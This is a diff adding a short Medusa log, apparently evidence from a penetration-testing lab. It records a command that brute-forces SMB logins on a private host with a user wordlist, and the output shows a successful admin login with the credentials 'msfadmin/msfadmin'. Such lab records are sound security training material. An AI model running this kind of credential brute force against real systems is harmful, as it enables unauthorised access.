@@ -1,0 +1,4 @@
+# Medusa v.2.3 (2026-12-18 21:51:39)
+# medusa -h 172.18.0.10 -U wordlists/usuarios-smb.txt -p msfadmin -M smbnt -t 1 -O evidencias/smb-controle.log 
+2026-12-18 21:51:39 ACCOUNT FOUND: [smbnt] Host: 172.18.0.10 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+# Medusa has finished (2026-12-18 21:51:39).
